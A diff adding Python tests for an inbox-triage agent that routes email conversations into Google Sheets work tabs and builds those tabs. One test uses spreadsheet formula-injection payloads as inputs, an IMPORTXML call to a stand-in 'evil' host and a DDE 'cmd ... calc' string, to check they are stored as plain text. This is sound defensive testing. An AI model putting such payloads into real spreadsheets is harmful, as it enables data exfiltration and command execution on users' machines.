@@ -2229,3 +2229,346 @@ def test_only_the_first_thousand_characters_of_a_from_header_are_ever_parsed():
                          ("Riya Shah (riya@acme.example) <riya@acme.example>", "Riya Shah"), ("", "")):
         assert wt.display_name(header) == name
     assert wt.sent_by("x" * 5000 + " <Her@Firm.com>", "her@firm.com")
+
+
+# --------------------------------------------------------------------------- #
+# Work tabs (v2, S4) — the tabs she confirmed in Agent Hub: which conversation
+# goes to which (one rule, code only), what a tab says, and how it is made.
+# --------------------------------------------------------------------------- #
+
+from app.services import firestore_repo as _repo  # noqa: E402
+from inbox_triage_agent import work_views as wk  # noqa: E402
+
+WK_NOW = FT_NOW
+
+
+def _conv(
+    thread="w1", *subjects, sender="riya@acme.example", due=None, status=wt.STATUS_WAITING_ON_US,
+    action="Send the shortlist.", hours_ago=30, inbound_hours_ago=None,
+) -> wt.Process:
+    """A conversation for the work-tab rules: ``subjects`` (its title is the
+    first), the other side's address, a due date ``due`` days from today."""
+    subjects = subjects or ("Paralegal search",)
+    latest = WK_NOW - timedelta(hours=hours_ago)
+    inbound = WK_NOW - timedelta(hours=hours_ago if inbound_hours_ago is None else inbound_hours_ago)
+    return wt.Process(
+        thread_id=thread, title=subjects[0], type_label="Reply needed", status=status,
+        next_action=action, waiting_days=max(0, hours_ago // 24),
+        due=None if due is None else FT_TODAY + timedelta(days=due), mails=2,
+        latest_link=sl.message_link("m-" + thread), latest_at=latest, counterpart="Riya Shah",
+        subjects=tuple(subjects), counterpart_address=sender, inbound_at=inbound,
+    )
+
+
+def _item(tab_id, name, *, key=None, about="", state="ours", order=0, signals=()) -> wk.Item:
+    """A tab as the panel stores it; ``signals`` are ``(kind, value,
+    precision)``, copied onto a kept suggestion as S5 copies them."""
+    return wk.Item(id=tab_id, name=name, about=about, source="suggested" if key else "own", key=key,
+                   state=state, order=order, signals=tuple(
+                       {"kind": kind, "value": value, "hit": 0.5, "precision": precision}
+                       for kind, value, precision in signals))
+
+
+def test_the_routing_constants_are_named_and_a_route_of_this_rule_is_one_the_store_takes():
+    assert wk.ROUTED_BY_RULE == _repo.ROUTE_BY_RULE, "the store's own word for code routing"
+    assert isinstance(wk.ROUTING_VERSION, str) and wk.ROUTING_VERSION
+    assert (wk.OWN_WORD_MIN_CHARS, wk.OWN_WORD_PRECISION, wk.WORK_MAX_ROWS) == (4, 0.5, 200)
+    entry = {"t": "t_0123abcd", "tv": wk.ROUTING_VERSION, "ts": wk.ROUTED_BY_RULE,
+             "seen": WK_NOW.isoformat()}
+    assert _repo.inbox_route_problem("thread-1", entry) is None
+    assert _repo.inbox_route_problem("thread-1", {**entry, "t": None}) is None, "no tab is a route too"
+
+
+def test_a_suggested_tab_takes_a_conversation_by_a_verified_keyword_in_any_subject_or_by_the_senders_domain():
+    rules = wk.rules_for([
+        _item("t_hire", "Hiring", key="k1", signals=[("keyword", "interview", 0.9)]),
+        _item("t_bill", "Client billing", key="k2", order=1,
+              signals=[("keyword", "invoice", 0.8), ("domain", "acme.co.uk", 0.7)]),
+    ])
+    assert wk.best_tab(("Interview slots for Friday",), "", rules) == "t_hire"
+    assert wk.best_tab(("Re: catch-up", "Invoices for November"), "", rules) == "t_bill", \
+        "any subject of the conversation, and the Profiler's own matcher (a plural ending)"
+    assert wk.best_tab(("Quick question",), "acme.co.uk", rules) == "t_bill", "the other side's domain"
+    assert wk.best_tab(("Quick question",), "other.example", rules) is None, "nothing matched: no work tab"
+    assert wk.best_tab(("Interviewer feedback",), "", rules) == "t_hire", \
+        "the Profiler's matcher, exactly as it measured the signal"
+    # The domain is the registrable domain of the other side's ADDRESS; free
+    # mail and her own organisation never equal a signal.
+    process = _conv("w1", "Hello", sender="Billing <billing@mail.acme.co.uk>")
+    assert wk.route([process], rules, own_domain="firm.com") == {"w1": "t_bill"}
+    gmail = _conv("w2", "Hello", sender="someone@gmail.com")
+    own = _conv("w3", "Hello", sender="colleague@firm.com")
+    assert wk.domain_of(gmail, own_domain="firm.com") == "personal"
+    assert wk.domain_of(own, own_domain="firm.com") == "internal"
+
+
+def test_the_best_score_wins_a_tie_goes_to_the_higher_precision_then_to_the_tab_listed_first():
+    def two(a_signals, b_signals, *, flip=False):
+        a = _item("t_a", "Renewals", key="a", signals=a_signals)
+        b = _item("t_b", "Contracts", key="b", order=1, signals=b_signals)
+        if flip:
+            a, b = (_dc.replace(b, order=0), _dc.replace(a, order=1))
+        return wk.rules_for([a, b] if not flip else [a, b])
+
+    rules = two([("keyword", "contract", 0.6), ("keyword", "renewal", 0.6)], [("keyword", "contract", 0.9)])
+    assert wk.best_tab(("Contract renewal for Acme",), "", rules) == "t_a", "1.2 beats 0.9"
+    assert wk.best_tab(("Contract for Acme",), "", rules) == "t_b", "0.9 beats 0.6"
+    rules = two([("keyword", "contract", 0.4), ("keyword", "renewal", 0.4)], [("keyword", "contract", 0.8)])
+    assert wk.best_tab(("Contract renewal",), "", rules) == "t_b", "equal sums: the higher single precision"
+    same = [("keyword", "contract", 0.7)]
+    assert wk.best_tab(("Contract",), "", two(same, same)) == "t_a", "everything equal: the tab she listed first"
+    assert wk.best_tab(("Contract",), "", two(same, same, flip=True)) == "t_b"
+
+
+def test_a_tab_of_her_own_is_matched_by_the_whole_content_words_of_its_name_and_about():
+    assert wk.own_words("Vendor contracts", "Renewals and the paperwork with our vendors") == (
+        "vendor", "contracts", "renewals", "paperwork", "vendors")
+    assert wk.own_words("Tax", "The new plan for this year") == ("plan", "year"), \
+        "fewer than four letters, stop words and the Profiler's generic words are out"
+    assert wk.own_words("Important stuff", "Emails and updates") == (), "nothing to match: no rule at all"
+    assert wk.rules_for([_item("t_x", "Important stuff", about="Emails and updates")]) == []
+    rules = wk.rules_for([_item("t_own", "Board plan", about="Q3 board deck")])
+    (rule,) = rules
+    assert rule.by_words and rule.words == ("board", "plan", "deck")
+    assert wk.best_tab(("Board meeting moved",), "", rules) == "t_own"
+    assert wk.best_tab(("Plans for Q3",), "", rules) == "t_own", "a plural ending is allowed"
+    assert wk.best_tab(("Planet Fitness offer",), "", rules) is None, "a whole word, nothing longer"
+    assert wk.best_tab(("Onboarding checklist",), "", rules) is None, "not inside another word"
+    assert wk.best_tab(("Deck",), "", rules) == "t_own"
+    assert wk.own_word_pattern("invoice").search("Invoices due") and not wk.own_word_pattern("invoice").search("invoiced")
+    assert wk.own_word_pattern("agency").search("Two agencies") and wk.own_word_pattern("agencies").search("one agency")
+    assert wk.own_word_pattern("boxes").search("one box") and not wk.own_word_pattern("class").search("clas")
+
+
+def test_her_own_words_weigh_an_even_chance_against_a_measured_signal():
+    rules = wk.rules_for([
+        _item("t_sug", "Hiring", key="k", signals=[("keyword", "interview", 0.9)]),
+        _item("t_own", "Interview scheduling", order=1),
+    ])
+    assert wk.best_tab(("Interview on Monday",), "", rules) == "t_sug", "0.9 beats one word (0.5)"
+    assert wk.best_tab(("Interview scheduling for Monday",), "", rules) == "t_own", "two words (1.0) beat 0.9"
+
+
+def test_a_kept_suggestion_routes_by_the_signals_on_its_own_item_and_without_any_by_its_words():
+    """S5 copies a kept suggestion's verified signals onto the item, so a
+    later proposal cannot take them away: the rule never reads the profile."""
+    (rule,) = wk.rules_for([_item("t_s", "Lease renewals", key="k", signals=[("keyword", "lease", 0.8)])])
+    assert rule.keywords == (("lease", 0.8),) and not rule.by_words
+    bare = wk.rules_for([_item("t_s", "Lease renewals", key="vanished", about="Office lease paperwork")])
+    (rule,) = bare
+    assert rule.by_words and "lease" in rule.words, "a suggestion with no signal: by its name and about"
+    assert wk.best_tab(("Lease for the Pune office",), "", bare) == "t_s"
+    unreadable = wk.Item(id="t_s", name="Lease renewals", about="", source="suggested", key="k", state="ours",
+                         order=0, signals=({"kind": "keyword", "value": "x", "precision": "high"},
+                                           {"kind": "domain", "value": "", "precision": 0.5}))
+    assert wk.rules_for([unreadable])[0].by_words, "a signal that cannot be read is no signal"
+    own_with_signals = _dc.replace(_item("t_o", "Board plan"), signals=({"kind": "keyword", "value": "x", "precision": 1.0},))
+    assert wk.rules_for([own_with_signals])[0].by_words, "a tab of her own has no measured signals"
+    doc = {"tabs": {"items": [{"id": "t_s", "name": "Leases", "key": "k", "state": "ours",
+                               "signals": [{"kind": "keyword", "value": "lease", "precision": 0.8}, "junk"],
+                               "open": 3, "your_move": True}]}}
+    (item,) = wk.items_of(doc)
+    assert item.signals == ({"kind": "keyword", "value": "lease", "precision": 0.8},)
+    assert (item.open, item.your_move) == (3, None), "counts read with defaults"
+
+
+def test_one_conversation_goes_to_at_most_one_tab_and_route_covers_every_conversation():
+    rules = wk.rules_for([_item("t_a", "Invoices"), _item("t_b", "Interviews", order=1)])
+    convs = [_conv("1", "Invoice 44"), _conv("2", "Interview Friday"), _conv("3", "Lunch?"),
+             _conv("4", "Invoice for the interview room")]
+    assert wk.route(convs, rules, own_domain="") == {"1": "t_a", "2": "t_b", "3": None, "4": "t_a"}
+    assert wk.route(convs, [], own_domain="") == dict.fromkeys(("1", "2", "3", "4"))
+
+
+def test_the_panel_entries_move_by_id_only_where_the_panel_has_not_moved_them_since():
+    """S4 writes ``state`` (+ ``state_at``), ``sheet_id``, ``open``,
+    ``your_move`` — and her name only for a rename she made in Sheets — on
+    her ``tabs.items[]``, inside S5's transaction. Never on an ``off`` item,
+    never her list's version or answers."""
+    stored = {"tabs": {"version": 4, "answered_at": "A", "dismissed_at": None, "items": [
+        {"id": "t_a", "name": "Hiring", "state": "being_made", "signals": [{"kind": "keyword"}], "about": "x"},
+        {"id": "t_b", "name": "Billing", "state": "off", "sheet_id": 712501},
+        {"id": "t_c", "name": "Vendors", "state": "being_made"},
+        {"id": "t_d", "name": "Leases", "state": "ours", "sheet_id": 712503, "open": 1, "your_move": 1},
+    ]}}
+    changes = {
+        "t_a": wk.ItemChange(state="filling", expect="being_made", sheet_id=712500),
+        "t_b": wk.ItemChange(state="deleted", expect="off", sheet_id=None),           # off: never written
+        "t_c": wk.ItemChange(state="filling", expect="claimed", sheet_id=712502),     # the panel moved it
+        "t_d": wk.ItemChange(open=7, your_move=2, name="Leases (mine)", expect_name="Leases"),
+        "t_zz": wk.ItemChange(state="ours", expect="filling"),                        # not in her list
+    }
+    patch = wk.items_patch(stored, changes, now=WK_NOW)
+    assert set(patch) == {"tabs"} and set(patch["tabs"]) == {"items"}, "version and answers are not written"
+    a, b, c, d = patch["tabs"]["items"]
+    assert a == {"id": "t_a", "name": "Hiring", "state": "filling", "signals": [{"kind": "keyword"}], "about": "x",
+                 "sheet_id": 712500, "state_at": WK_NOW.isoformat()}
+    assert b == stored["tabs"]["items"][1], "an off item is never written"
+    assert c == {"id": "t_c", "name": "Vendors", "state": "being_made", "sheet_id": 712502}, \
+        "the state only while it is still the one read; the rest of the change lands"
+    assert d == {"id": "t_d", "name": "Leases (mine)", "state": "ours", "sheet_id": 712503, "open": 7, "your_move": 2}
+    assert wk.items_patch(stored, {"t_d": wk.ItemChange(name="X", expect_name="Renamed in the panel")}, now=WK_NOW) \
+        is None, "her panel rename since stands over a Sheets rename"
+    assert wk.items_patch(stored, {"t_c": wk.ItemChange(open=3)}, now=WK_NOW) is None, \
+        "no counts on a tab that is not filled"
+    assert wk.items_patch(None, changes, now=WK_NOW) is None and wk.items_patch(stored, {}, now=WK_NOW) is None
+
+
+def test_when_and_next_action_say_how_each_kind_of_row_stands():
+    late = _conv("late", due=-3)
+    soon = _conv("soon", due=1)
+    mine = _conv("mine", hours_ago=50)
+    theirs = _conv("theirs", status=wt.STATUS_WAITING_ON_THEM, action="")
+    chase = _conv("chase", status=wt.STATUS_CHASING, action="")
+    fyi = _conv("fyi", action="")
+    dated_no_action = _conv("dna", due=0, action="")
+    assert [wk.when_text(p, WK_NOW) for p in (late, soon, mine, theirs, chase, fyi, dated_no_action)] == [
+        "Overdue 3 days", "Tomorrow", "Waiting 2 days", "Waiting on them", "Waiting on them", "FYI", "Today"]
+    due = wt.focus_due
+    assert wk.action_text(theirs, None) == sl.WORK_ACTION_THEIRS
+    assert wk.action_text(fyi, None) == sl.WORK_ACTION_FYI
+    assert wk.action_text(dated_no_action, due(dated_no_action, local=WK_NOW)) == sl.FOCUS_NO_ACTION
+    assert wk.action_text(mine, None) == "Send the shortlist."
+
+
+def test_rows_are_overdue_then_due_soonest_then_her_move_then_theirs_then_the_rest_each_newest_first():
+    rows = [
+        _conv("fyi-old", action="", hours_ago=90), _conv("theirs-new", status=wt.STATUS_WAITING_ON_THEM, action="", hours_ago=2),
+        _conv("mine-old", hours_ago=80), _conv("soon", due=2), _conv("late-1", due=-1),
+        _conv("mine-new", hours_ago=3), _conv("late-5", due=-5), _conv("fyi-new", action="", hours_ago=1),
+        _conv("theirs-old", status=wt.STATUS_CHASING, action="", hours_ago=100), _conv("today", due=0),
+    ]
+    built = wk.view(rows, local=WK_NOW)
+    assert [p.thread_id for p in built.shown] == [
+        "late-5", "late-1", "today", "soon", "mine-new", "mine-old", "theirs-new", "theirs-old",
+        "fyi-new", "fyi-old"]
+    assert built.counts() == {"open": 10, "your_move": 8, "new_24h": 3, "overdue": 2}, \
+        "your move by status (Waiting on us / Overdue reply), new by the newest email she did not send"
+
+
+def test_new_in_24_hours_is_the_newest_email_she_did_not_send():
+    assert wt.new_lately(_conv("a", inbound_hours_ago=23), local=WK_NOW)
+    assert not wt.new_lately(_conv("b", hours_ago=1, inbound_hours_ago=25), local=WK_NOW), \
+        "her own reply an hour ago is not new mail"
+    assert not wt.new_lately(_dc.replace(_conv("c"), inbound_at=None), local=WK_NOW)
+
+
+def test_a_tab_says_how_many_are_open_how_many_wait_on_her_and_what_is_overdue_and_caps_at_two_hundred():
+    rows = [_conv(f"t{i:03d}", f"Invoice {i}", hours_ago=i + 1) for i in range(203)] + [_conv("late", due=-2)]
+    built = wk.view(rows, local=WK_NOW)
+    grid = wk.content(built, local=WK_NOW, reading=False, by_words=False)
+    assert grid[0][0] == "204 open conversations of this kind. 204 wait on you. 1 is overdue. Showing the first 200."
+    assert grid[1][0] == sl.WORK_HOW and grid[2] == list(sl.WORK_HEADERS)
+    assert len(grid) == 3 + 200 + 1 + 2 == wk.LAST_ROW
+    assert grid[3][:6] == ["Overdue 2 days", "Send the shortlist.", "Paralegal search", "Riya Shah",
+                           "Waiting on us", "Sun 6 Dec"]
+    assert grid[3][6] == sl.message_link("m-late")
+    assert grid[-2][0] == "4 more are not shown. They move up as you clear the rows above."
+    assert grid[-1][0] == sl.WORK_PICKED_SUGGESTED
+    assert wk.content(built, local=WK_NOW, reading=False, by_words=True)[-1][0] == sl.WORK_PICKED_OWN
+    one = wk.content(wk.view([_conv("x", status=wt.STATUS_WAITING_ON_THEM, action="")], local=WK_NOW),
+                     local=WK_NOW, reading=False, by_words=True)
+    assert one[0][0] == "1 open conversation of this kind." and len(one) == 3 + 1 + 1 + 1, "no over-cap line"
+    empty = wk.content(wk.view([], local=WK_NOW), local=WK_NOW, reading=False, by_words=True)
+    assert [row[0] for row in empty] == [sl.WORK_STORY_NONE, sl.WORK_HOW_EMPTY, "When"]
+    reading = wk.content(wk.view([], local=WK_NOW), local=WK_NOW, reading=True, by_words=True)
+    assert reading[0][0] == sl.WORK_STORY_NONE_READING and reading[1][0].startswith(sl.FOCUS_READING_PREFIX)
+
+
+def test_a_work_tab_is_written_whole_as_text_with_her_filter_cleared_and_the_link_a_run():
+    hostile = _conv("h", '=IMPORTXML("http://evil")', action="+cmd|' /C calc'!A0")
+    grid = wk.content(wk.view([hostile], local=WK_NOW), local=WK_NOW, reading=False, by_words=True)
+    requests = wk.content_requests(912, grid, stamp="Updated Tue 8 Dec at 12:00 pm (GMT+5:30)")
+    assert requests[0] == {"clearBasicFilter": {"sheetId": 912}}
+    sw._views_only(requests, {912})
+    sw._raw_only(requests, what="a view")
+    rows = _rect(requests)["rows"]
+    assert len(rows) == wk.LAST_ROW, "the whole rectangle, every write"
+    assert rows[3]["values"][2]["userEnteredValue"] == {"stringValue": '=IMPORTXML("http://evil")'}
+    assert rows[3]["values"][6]["userEnteredValue"] == {"stringValue": "Open email"}
+    assert rows[0]["values"][6]["userEnteredValue"] == {"stringValue": "Updated Tue 8 Dec at 12:00 pm (GMT+5:30)"}
+
+
+def test_a_work_tab_is_made_whole_in_one_batch_marker_last_with_no_colour_and_no_formula():
+    meta = _focus_meta(("agentos.a12.work.t_old", "712500"))
+    requests = wk.creation_requests(meta, "t_old", "Hiring", sheet_id=712501, index=6)
+    kinds = [next(iter(r)) for r in requests]
+    assert kinds[0] == "deleteDeveloperMetadata", "the marker of the tab she deleted goes first"
+    assert kinds[1] == "addSheet" and kinds[-1] == "createDeveloperMetadata"
+    props = requests[1]["addSheet"]["properties"]
+    assert (props["sheetId"], props["title"], props["index"]) == (712501, "Hiring", 6)
+    assert props["gridProperties"] == {"rowCount": sl.WORK_GRID_ROWS, "columnCount": 7, "frozenRowCount": 3}
+    assert "tabColorStyle" not in props, "blue marks only the tab to open first"
+    assert requests[-1]["createDeveloperMetadata"]["developerMetadata"] == {
+        "metadataKey": "agentos.a12.work.t_old", "metadataValue": "712501",
+        "location": {"spreadsheet": True}, "visibility": "DOCUMENT"}
+    sw._raw_only(requests, what="a work tab")
+    assert not any("=" in str((c.get("userEnteredValue") or {}).get("formulaValue", ""))
+                   for r in requests for row in (r.get("updateCells") or {}).get("rows", []) for c in row["values"])
+    protected = next(r["addProtectedRange"]["protectedRange"] for r in requests if "addProtectedRange" in r)
+    assert protected["warningOnly"] is True and protected["range"] == {"sheetId": 712501}
+    header = next(r["updateCells"] for r in requests if "updateCells" in r)["rows"][2]["values"]
+    assert [c["userEnteredValue"]["stringValue"] for c in header] == list(sl.WORK_HEADERS)
+    wraps = [r["repeatCell"]["cell"]["userEnteredFormat"].get("wrapStrategy") for r in requests
+             if "repeatCell" in r and r["repeatCell"]["range"].get("startRowIndex") == sl.FOCUS_FIRST_ROW - 1
+             and r["repeatCell"]["range"].get("endColumnIndex", 0) - r["repeatCell"]["range"].get("startColumnIndex", 0) == 1]
+    assert wraps[-7:] == list(sl.WORK_COLUMN_WRAPS) and sl.WORK_COLUMN_WRAPS[-1] == "CLIP" \
+        and sl.WORK_COLUMN_WRAPS[1:6] == ("WRAP",) * 5, "everything wraps but the link"
+
+
+def test_whose_work_tab_it_is_is_decided_by_its_marker_then_by_any_tab_of_that_title():
+    tabs = {"Inbox": 0, "Hiring (mine)": 712500, "Payroll": 9}
+    meta = _focus_meta(("agentos.a12.work.t_a", "712500"), ("agentos.a12.work.t_b", "712600"))
+    assert wk.standing(meta, tabs, "t_a", "Hiring") == ("ours", 712500, "Hiring (mine)"), \
+        "the agent's whatever she called it"
+    assert wk.standing(meta, tabs, "t_b", "Billing") == ("deleted", None, ""), "marker, no tab: she deleted it"
+    assert wk.standing(meta, tabs, "t_c", "payroll ") == ("claimed", None, ""), "a tab of hers, in any case"
+    assert wk.standing(meta, tabs, "t_c", "Act within 3 days") == ("claimed", None, ""), "the agent's own names"
+    assert wk.standing(meta, tabs, "t_c", "Dashboard") == ("claimed", None, "")
+    assert wk.standing(meta, tabs, "t_c", "Vendors") == ("absent", None, "")
+    assert wk.marked(meta, tabs) == {"t_a": ("ours", 712500), "t_b": ("deleted", None)}
+    taken = {0, 9, 712500}
+    assert wk.free_sheet_id(taken, meta) == 712501
+    assert wk.free_sheet_id({0}, meta) == 712501, "712500 is still named by a marker"
+    busy = _focus_meta(("agentos.a12.worktree", "712501"), ("agentos.a12.work.t_a", "712500"))
+    assert wk.free_sheet_id({0}, busy) == 712502, "clear of every id any agentos.a12.* marker names"
+
+
+def test_the_panel_list_is_read_with_defaults_and_a_bad_entry_names_no_tab():
+    doc = {"tabs": {"items": [
+        {"id": "t_aaaaaaaaaa", "name": "Hiring", "about": "Interviews", "key": "k1", "state": "being_made"},
+        {"id": "t_bbbbbbbbbb", "name": "Mine", "key": None, "state": "ours"},
+        {"id": "t_aaaaaaaaaa", "name": "Again", "state": "ours"},      # a repeated id
+        {"id": "bad id/../x", "name": "Hack", "state": "ours"},        # not an id
+        {"id": "t_cccccccccc", "name": "   ", "state": "ours"},        # no name
+        "junk",
+    ]}}
+    items = wk.items_of(doc)
+    assert [(i.id, i.name, i.source, i.key, i.state, i.order) for i in items] == [
+        ("t_aaaaaaaaaa", "Hiring", "suggested", "k1", "being_made", 0),
+        ("t_bbbbbbbbbb", "Mine", "own", None, "ours", 1)]
+    assert wk.items_of({}) == [] and wk.items_of({"tabs": {"items": "x"}}) == []
+    assert wk.record_of({"work_tabs": {"t_x": {"state": "ours"}}}, "t_x") == {"state": "ours"}
+    assert wk.record_of({"work_tabs": "x"}, "t_x") == {}
+    assert _item("t", "  Client   billing  ").title == "Client billing"
+
+
+def test_the_paused_stamp_says_since_when_it_was_last_updated():
+    assert wk.paused_text(datetime(2026, 12, 8, 15, 40, tzinfo=sl_triage.TEAM_TIMEZONE)) == (
+        "Paused: not updated since Tue 8 Dec at 3:40 pm (GMT+5:30). Turn it back on in Inbox Triage in Agent Hub.")
+    assert wk.paused_text(None) == sl.WORK_PAUSED_NEVER
+
+
+def test_a_conversation_carries_its_subjects_the_other_sides_address_and_when_they_last_wrote():
+    them = _ft_mail("a", 3)
+    them = _dc.replace(them, subject="Paralegal search", sender='"Riya" <riya@acme.example>')
+    me = _dc.replace(_ft_mail("b", 2), subject="Re: Paralegal search - shortlist", from_me=True,
+                     sender="her@firm.com")
+    again = _dc.replace(_ft_mail("c", 1), subject="RE: paralegal SEARCH", sender='"Dev" <dev@acme.example>')
+    process = _only(them, me, again)
+    assert process.subjects == ("Paralegal search", "Paralegal search - shortlist"), \
+        "distinct, reply prefixes off, case ignored, oldest first"
+    assert process.counterpart_address == "dev@acme.example"
+    assert process.inbound_at == again.received_at
+    many = [_dc.replace(_ft_mail(f"m{i}", 1), subject=f"Topic {i}") for i in range(30)]
+    assert len(_only(*many).subjects) == wt.ROUTING_SUBJECTS_MAX
